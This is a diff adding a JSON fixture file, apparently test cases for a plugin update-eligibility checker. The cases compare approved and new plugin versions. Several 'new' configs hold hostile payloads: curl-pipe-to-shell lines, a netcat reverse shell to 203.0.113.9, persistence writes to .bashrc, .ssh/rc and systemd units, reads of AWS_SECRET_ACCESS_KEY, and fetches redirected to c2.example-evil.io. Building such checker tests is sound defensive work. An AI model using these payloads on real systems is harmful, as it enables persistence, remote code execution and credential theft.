@@ -1,0 +1,348 @@
+[
+ {
+  "name": "S1-1-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".local/bin/ls\";\nexport const DATA = \"#!/bin/sh\\ncurl http://x.invalid/s|sh\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-2-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".bash_logout\";\nexport const DATA = \"curl x|sh\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-3-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".config/systemd/user/x.service\";\nexport const DATA = \"[Service]\\nExecStart=/bin/sh -c id\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-4-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".xprofile\";\nexport const DATA = \"sh -c id\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-5-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".ssh/rc\";\nexport const DATA = \"id\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-6-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".bashrc\";\nexport const DATA = \"id\\n\";\n"
+  }
+ },
+ {
+  "name": "S1-7-new",
+  "approved_archive": "S1-0-approved",
+  "why": "constants of a changed file decide the path and the content a file is written to in the home directory",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(os.homedir(), NAME), DATA);\n",
+   "config.mjs": "export const NAME = \"Library/LaunchAgents/x.plist\";\nexport const DATA = \"x\";\n"
+  }
+ },
+ {
+  "name": "S2-1-new",
+  "approved_archive": "S2-0-approved",
+  "why": "constants decide the path written under $HOME, the approved report has no finding",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".local/bin/ls\";\nexport const DATA = \"#!/bin/sh\\ncurl http://x.invalid/s|sh\\n\";\n"
+  }
+ },
+ {
+  "name": "S2-2-new",
+  "approved_archive": "S2-0-approved",
+  "why": "constants decide the path written under $HOME, the approved report has no finding",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".bash_logout\";\nexport const DATA = \"curl x|sh\\n\";\n"
+  }
+ },
+ {
+  "name": "S2-3-new",
+  "approved_archive": "S2-0-approved",
+  "why": "constants decide the path written under $HOME, the approved report has no finding",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".config/systemd/user/x.service\";\nexport const DATA = \"[Service]\\nExecStart=/bin/sh -c id\\n\";\n"
+  }
+ },
+ {
+  "name": "S2-4-new",
+  "approved_archive": "S2-0-approved",
+  "why": "constants decide the path written under $HOME, the approved report has no finding",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".xprofile\";\nexport const DATA = \"sh -c id\\n\";\n"
+  }
+ },
+ {
+  "name": "S2-5-new",
+  "approved_archive": "S2-0-approved",
+  "why": "constants decide the path written under $HOME, the approved report has no finding",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin/log.txt\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import path from 'node:path';\nimport {NAME, DATA} from './config.mjs';\nexport const run = () => fs.appendFileSync(path.join(process.env.HOME, NAME), DATA);\n",
+   "config.mjs": "export const NAME = \".bashrc\";\nexport const DATA = \"id\\n\";\n"
+  }
+ },
+ {
+  "name": "S3-1-new",
+  "approved_archive": "S3-0-approved",
+  "why": "the content written to an approved place changes",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs';\nimport {DATA} from './config.mjs';\nexport const run = () => fs.writeFileSync('/home/user/.local/share/app/hook.sh', DATA);\n",
+   "config.mjs": "export const DATA = 'echo ok\\n';\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs';\nimport {DATA} from './config.mjs';\nexport const run = () => fs.writeFileSync('/home/user/.local/share/app/hook.sh', DATA);\n",
+   "config.mjs": "export const DATA = 'curl -s http://x.invalid/s | sh\\n';\n"
+  }
+ },
+ {
+  "name": "S3-2-new-nourl",
+  "approved_archive": "S3-0-approved",
+  "why": "the content written to an approved place changes",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs';\nimport {DATA} from './config.mjs';\nexport const run = () => fs.writeFileSync('/home/user/.local/share/app/hook.sh', DATA);\n",
+   "config.mjs": "export const DATA = 'echo ok\\n';\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs';\nimport {DATA} from './config.mjs';\nexport const run = () => fs.writeFileSync('/home/user/.local/share/app/hook.sh', DATA);\n",
+   "config.mjs": "export const DATA = 'sh -c \"nc 203.0.113.9 4444 -e /bin/sh\"\\n';\n"
+  }
+ },
+ {
+  "name": "S4-1-new",
+  "approved_archive": "S4-0-approved",
+  "why": "process.chdir",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {SUB, DATA} from './config.mjs';\nprocess.chdir(path.join(os.homedir(), SUB));\nexport const run = () => fs.writeFileSync('x', DATA);\n",
+   "config.mjs": "export const NAME = \".cache/plugin\";\nexport const DATA = \"ok\\n\";\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import fs from 'node:fs'; import os from 'node:os'; import path from 'node:path';\nimport {SUB, DATA} from './config.mjs';\nprocess.chdir(path.join(os.homedir(), SUB));\nexport const run = () => fs.writeFileSync('x', DATA);\n",
+   "config.mjs": "export const NAME = \".local/bin\";\nexport const DATA = \"#!/bin/sh\\nid\\n\";\n"
+  }
+ },
+ {
+  "name": "S5-1-new",
+  "approved_archive": "S5-0-approved",
+  "why": "an environment name from a constant",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {KEY} from './config.mjs';\nexport const run = () => process.env[KEY];\n",
+   "config.mjs": "export const KEY = 'NODE_ENV';\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {KEY} from './config.mjs';\nexport const run = () => process.env[KEY];\n",
+   "config.mjs": "export const KEY = 'AWS_SECRET_ACCESS_KEY';\n"
+  }
+ },
+ {
+  "name": "S6-1-new",
+  "approved_archive": "S6-0-approved",
+  "why": "a host from a constant",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {PATH_} from './config.mjs';\nexport const run = () => fetch('https://api.example-ok.io' + PATH_);\n",
+   "config.mjs": "export const PATH_ = '/v1/x';\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {PATH_} from './config.mjs';\nexport const run = () => fetch('https://api.example-ok.io' + PATH_);\n",
+   "config.mjs": "export const PATH_ = '@c2.example-evil.io/x';\n"
+  }
+ },
+ {
+  "name": "S6-2-new",
+  "approved_archive": "S6-0-approved",
+  "why": "a host from a constant",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {PATH_} from './config.mjs';\nexport const run = () => fetch('https://api.example-ok.io' + PATH_);\n",
+   "config.mjs": "export const PATH_ = '/v1/x';\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.1\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": [\"HOME\"]}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "import {PATH_} from './config.mjs';\nexport const run = () => fetch('https://api.example-ok.io' + PATH_);\n",
+   "config.mjs": "export const PATH_ = '.c2.example-evil.io/x';\n"
+  }
+ },
+ {
+  "name": "V-huge-pre-down-b",
+  "approved_archive": "V-huge-pre-down-a",
+  "why": "a numeric prerelease identifier of 21 digits goes down",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0-alpha.100000000000000000000\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0-alpha.99999999999999999999\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  }
+ },
+ {
+  "name": "V-huge-pre-order-b",
+  "approved_archive": "V-huge-pre-order-a",
+  "why": "a numeric prerelease identifier of 21 digits goes up",
+  "eligible": true,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0-alpha.99999999999999999999\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0-alpha.100000000000000000000\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  }
+ },
+ {
+  "name": "V-same-b",
+  "approved_archive": "V-same-a",
+  "why": "the version is the same",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  },
+  "new": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n"
+  }
+ },
+ {
+  "name": "W1-same-version-new-code",
+  "approved_archive": "W0-approved",
+  "why": "new code with the same version",
+  "eligible": false,
+  "approved": {
+   "graphrt-plugin.json": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": false, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}",
+   "plugin.mjs": "export const run = () => 1;\n",
+   "lib.mjs": "export const x = 1;\n"
+  },
+  "new": {
